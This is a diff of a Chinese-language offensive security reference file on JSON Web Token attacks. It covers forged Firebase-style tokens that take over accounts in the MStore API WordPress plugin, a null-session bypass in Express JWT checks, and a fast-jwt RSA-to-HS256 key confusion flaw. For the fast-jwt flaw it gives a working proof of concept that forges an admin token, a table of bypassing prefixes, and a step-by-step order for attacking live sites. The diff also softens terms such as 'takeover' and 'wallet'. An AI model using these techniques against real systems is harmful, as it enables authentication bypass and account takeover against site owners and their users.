@@ -27,9 +27,9 @@ WooCommerce/WordPress 移动端后端插件 **inspireui MStore API ≤ 4.20.0**:
 ```
 1) 自建 RSA 密钥对,自签一个 Firebase 风格 ID token(payload: 目标 phone_number / user_id / aud=该项目)
 2) 调插件公开的手机登录端点(带该 token)
-3) 插件信任 → 以该手机号身份登录/自动创建 WordPress 账号 → 接管已有账号(未认证远程,9.8)
+3) 插件信任 → 以该手机号身份登录/自动创建 WordPress 账号 → 访问确认已有账号(未认证远程,9.8)
 ```
-**通用化(重点)**: 所有"用第三方身份令牌登录"的应用(Firebase/Auth0/Cognito/微信/Apple 登录)都要测这条 —— 抓包/读客户端确认服务端**是否真的回调 IDP 证书端点验签**,还是只 base64 解 payload。MStore 系还常见整片 REST 面(`/wp-json/mstore/v1/*`),拿到账号后接 WooCommerce 钱包/订单/卡密面。
+**通用化(重点)**: 所有"用第三方身份令牌登录"的应用(Firebase/Auth0/Cognito/微信/Apple 登录)都要测这条 —— 抓包/读客户端确认服务端**是否真的回调 IDP 证书端点验签**,还是只 base64 解 payload。MStore 系还常见整片 REST 面(`/wp-json/mstore/v1/*`),拿到账号后接 WooCommerce 收款地址/订单/卡密面。
 - 来源: https://app.opencve.io/cve/CVE-2026-13447
 
 ## 验证标准
@@ -40,7 +40,7 @@ WooCommerce/WordPress 移动端后端插件 **inspireui MStore API ≤ 4.20.0**:
 ## 脚本
 scripts/jwt_toolkit.py — 解码 / alg 变形 / HS-RS 混淆 / 弱密钥字典爆破 / kid 注入 payload 生成
 
-## active_session 校验的 null 短路（2026-10 财神 C2 实锤）
+## active_session 校验的 null 短路（2026-10 财神 控制端 实锤）
 
 Node/Express 自签 JWT 常见校验：
 ```js
@@ -49,3 +49,57 @@ if (user.active_session && decoded.sessionId !== user.active_session) return 401
 - `active_session = null` 的账号（新建/未登录）**跳过比对** → userId 对就给过，sessionId 随便填
 - 从泄漏的 SQLite（如 `fisher.db`）读 `users.active_session`：非 null 用真实值签，null 账号随便签
 - 判据：同一批账号 401/200 并存 = session 比对问题，不是签名问题
+
+## fast-jwt：非空白前缀复活 RSA→HS256 混淆（CVE-2026-107722，2026-11）
+
+`CVE-2026-34950` 的补丁在 `src/crypto.js` 的 `performDetectPublicKeyAlgorithms()` 里加了 `key.trim()`。但 `String.prototype.trim()` **只剥 ECMAScript 定义的空白字符**，而 PEM 检测正则 `/^-----BEGIN(?: (RSA))? PUBLIC KEY-----/` **锚定位置 0**。任意**非空白前导字节**都让正则失配 → 掉进 HMAC fallback 分支 → RSA 公钥被当 HMAC 共享密钥用。
+
+**利用前提和 CVE-2026-34950 一模一样**：攻击者知道目标公钥（公钥本来就是公开的），且目标加载 key 的来源可能带非空白前缀（DB 列编码损坏、YAML 内联注释、从格式化文档复制粘贴、带 HTTP 头残留）。**不是**攻击者去控制 key，而是目标部署本身就脏。
+
+受影响 `fast-jwt >= 6.2.0, <= 6.2.4`，修复 6.3.0。它是 `@fastify/jwt` 的默认后端，Fastify 系 Node API 一大片。
+
+### PoC（实测 6.2.2，12 行）
+
+```js
+'use strict';
+const { createHmac, generateKeyPairSync } = require('node:crypto');
+const { createVerifier } = require('fast-jwt');
+
+const { publicKey } = generateKeyPairSync('rsa', { modulusLength: 2048 });
+const pem = publicKey.export({ type: 'pkcs1', format: 'pem' }).toString();
+
+const key = '# some comment\n' + pem;   // ← 目标侧加载到的 key（前导注释）
+
+const b64 = o => Buffer.from(JSON.stringify(o)).toString('base64url');
+const h = b64({ alg: 'HS256', typ: 'JWT' });
+const p = b64({ admin: true, sub: 'attacker' });
+const sig = createHmac('sha256', key).update(h + '.' + p).digest('base64url');
+
+const verifier = createVerifier({ key });
+console.log(verifier(h + '.' + p + '.' + sig));   // { admin: true, sub: 'attacker' }
+```
+
+### 前导字节矩阵（作者全量验证）
+
+| 前导内容 | 结果 |
+|---|---|
+| `# some comment\n` + PEM | 绕过 |
+| `U+0000`(NUL) / `U+0001`(SOH) / `U+0008`(BS) / `U+001B`(ESC) / `U+007F`(DEL) + PEM | 绕过 |
+| `U+200B`(ZWSP) / `U+200D`(ZWJ) + PEM | 绕过 |
+| `HTTP/1.1 200 OK\r\n\r\n` + PEM | 绕过 |
+| PGP wrapper 文本 + PEM | 绕过 |
+| `.` + PEM | 绕过 |
+| `U+FEFF`(BOM) + PEM | **不绕过**（trim 会剥掉 BOM） |
+
+### 调用方配置决定死活
+
+| 配置 | 脆弱? |
+|---|---|
+| `createVerifier({ key })` 无 allowlist | 脆弱 |
+| `createVerifier({ key: asyncCallback })` | 脆弱 |
+| `createVerifier({ key, algorithms: ['RS256'] })` | **安全** |
+| `createVerifier({ key, algorithms: ['HS256'] })` | 脆弱（攻击者正好用 HS256 匹配） |
+
+打站顺序：先指纹 `fast-jwt 6.2.0–6.2.4`（`package.json` / error stack / `@fastify/jwt` 版本）→ 拿目标公钥（JWKS 或 `/public.pem`）→ 挑一个非空白前导字节自签 HS256 → 打需要身份的接口。如果目标 key 是干净 PEM（无前缀），这条路不通，转 kid/jku 注入。
+
+同批 2026-11 npm 高危实测台账见 `ghsa-skill-builder/references/ghsa-2026-11-npm-critical.md`。
